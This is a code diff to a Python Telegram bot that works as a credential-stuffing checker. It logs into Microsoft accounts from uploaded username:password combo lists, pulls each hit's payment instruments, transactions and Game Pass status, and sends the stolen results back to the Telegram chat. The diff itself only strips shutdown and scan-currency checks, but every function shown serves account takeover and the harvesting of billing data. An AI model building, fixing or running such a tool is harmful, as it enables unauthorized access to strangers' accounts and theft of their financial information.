@@ -72,7 +72,7 @@ def is_authorized(chat_id: int) -> bool:
 
 
 def is_current_scan(chat_id: int, scan_id: int, cancel_event: threading.Event) -> bool:
-    if SHUTDOWN_EVENT.is_set() or cancel_event.is_set():
+    if cancel_event.is_set():
         return False
     with ACTIVE_SCANS_LOCK:
         entry = ACTIVE_SCANS.get(chat_id)
@@ -229,7 +229,7 @@ def parse_all_captures(pay_source: str, trans_source: str):
 
 
 def check_single_account(username: str, password: str, cancel_event: threading.Event):
-    if SHUTDOWN_EVENT.is_set() or cancel_event.is_set():
+    if cancel_event.is_set():
         return ("CANCELLED", None)
 
     session = requests.Session()
@@ -267,7 +267,7 @@ def check_single_account(username: str, password: str, cancel_event: threading.E
     }
 
     try:
-        if SHUTDOWN_EVENT.is_set() or cancel_event.is_set():
+        if cancel_event.is_set():
             return ("CANCELLED", None)
 
         resp = session.post(
@@ -279,7 +279,7 @@ def check_single_account(username: str, password: str, cancel_event: threading.E
             verify=False,
         )
 
-        if SHUTDOWN_EVENT.is_set() or cancel_event.is_set():
+        if cancel_event.is_set():
             return ("CANCELLED", None)
 
         source = resp.text
@@ -317,7 +317,7 @@ def check_single_account(username: str, password: str, cancel_event: threading.E
         )
 
         auth_resp = session.get(auth_get_url, allow_redirects=True, timeout=TIMEOUT, verify=False)
-        if SHUTDOWN_EVENT.is_set() or cancel_event.is_set():
+        if cancel_event.is_set():
             return ("CANCELLED", None)
 
         final_address = auth_resp.url
@@ -346,11 +346,11 @@ def check_single_account(username: str, password: str, cancel_event: threading.E
         trans_url = "https://paymentinstruments.mp.microsoft.com/v6.0/users/me/paymentTransactions"
 
         pay_resp = session.get(pay_url, headers=pay_headers, timeout=TIMEOUT, verify=False)
-        if SHUTDOWN_EVENT.is_set() or cancel_event.is_set():
+        if cancel_event.is_set():
             return ("CANCELLED", None)
 
         trans_resp = session.get(trans_url, headers=pay_headers, timeout=TIMEOUT, verify=False)
-        if SHUTDOWN_EVENT.is_set() or cancel_event.is_set():
+        if cancel_event.is_set():
             return ("CANCELLED", None)
 
         capture_data, sub_title = parse_all_captures(pay_resp.text, trans_resp.text)
@@ -358,7 +358,7 @@ def check_single_account(username: str, password: str, cancel_event: threading.E
         return ("HIT", {"capture": capture_data, "gamepass": is_gp})
 
     except Exception as e:
-        if SHUTDOWN_EVENT.is_set() or cancel_event.is_set():
+        if cancel_event.is_set():
             return ("CANCELLED", None)
         log_msg("CHECK_EXC", username, str(e))
         return ("ERROR", None)
@@ -367,14 +367,14 @@ def check_single_account(username: str, password: str, cancel_event: threading.E
 
 
 def send_temp_document(chat_id: int, scan_id: int, cancel_event: threading.Event, filename: str, lines, caption: str) -> None:
-    if not lines or not is_current_scan(chat_id, scan_id, cancel_event):
+    if not lines or cancel_event.is_set():
         return
     out_path = os.path.join(TEMP_DIR, filename)
     try:
         with open(out_path, "w", encoding="utf-8") as f:
             f.write("\n".join(lines) + "\n")
         for attempt in range(2):
-            if not is_current_scan(chat_id, scan_id, cancel_event):
+            if cancel_event.is_set():
                 return
             try:
                 with open(out_path, "rb") as doc:
@@ -492,11 +492,11 @@ def run_scan_job(chat_id: int, scan_id: int, combos, cancel_event: threading.Eve
         updater_thread.start()
 
     def worker(combo):
-        if not is_current_scan(chat_id, scan_id, cancel_event):
+        if cancel_event.is_set():
             return
         username, password = combo
         status, info = check_single_account(username, password, cancel_event)
-        if not is_current_scan(chat_id, scan_id, cancel_event) or status == "CANCELLED":
+        if cancel_event.is_set() or status == "CANCELLED":
             return
 
         if status == "HIT":
@@ -506,7 +506,7 @@ def run_scan_job(chat_id: int, scan_id: int, combos, cancel_event: threading.Eve
             hit_key = f"{username}:{password}"
 
             with lock:
-                if not is_current_scan(chat_id, scan_id, cancel_event):
+                if cancel_event.is_set():
                     return
                 stats["checked"] += 1
                 if hit_key in seen_hits:
@@ -519,7 +519,7 @@ def run_scan_job(chat_id: int, scan_id: int, combos, cancel_event: threading.Eve
                     games_only_lines.append(f"{username}:{password} | {capture_data} | العاب فقط")
         else:
             with lock:
-                if not is_current_scan(chat_id, scan_id, cancel_event):
+                if cancel_event.is_set():
                     return
                 stats["checked"] += 1
                 if status == "2FA":
@@ -533,7 +533,7 @@ def run_scan_job(chat_id: int, scan_id: int, combos, cancel_event: threading.Eve
     try:
         futures = [executor.submit(worker, c) for c in combos]
         for fut in as_completed(futures):
-            if not is_current_scan(chat_id, scan_id, cancel_event):
+            if cancel_event.is_set():
                 for pending in futures:
                     pending.cancel()
                 break
@@ -563,7 +563,7 @@ def run_scan_job(chat_id: int, scan_id: int, combos, cancel_event: threading.Eve
                 ACTIVE_SCANS.pop(chat_id, None)
 
     elapsed = round(time.time() - start_ts, 2)
-    if SHUTDOWN_EVENT.is_set() or cancel_event.is_set() or not is_current_scan(chat_id, scan_id, cancel_event):
+    if cancel_event.is_set():
         log_msg("SCAN_CANCELLED", f"{chat_id}#{scan_id}", f"Stopped at {stats['checked']}/{total} in {elapsed}s")
         return
 
@@ -617,7 +617,7 @@ def cmd_start(message):
 @bot.message_handler(content_types=["document"])
 def handle_document(message):
     global SCAN_SEQ
-    if not is_authorized(message.chat.id) or SHUTDOWN_EVENT.is_set():
+    if not is_authorized(message.chat.id):
         return
 
     doc = message.document
@@ -682,10 +682,6 @@ def handle_document(message):
 def handle_sigterm(signum, frame):
     log_msg("SIGNAL", "bot", f"Received signal {signum}, shutting down cleanly")
     SHUTDOWN_EVENT.set()
-    with ACTIVE_SCANS_LOCK:
-        for entry in ACTIVE_SCANS.values():
-            if entry.get("cancel_event"):
-                entry["cancel_event"].set()
     try:
         bot.stop_polling()
     except Exception:
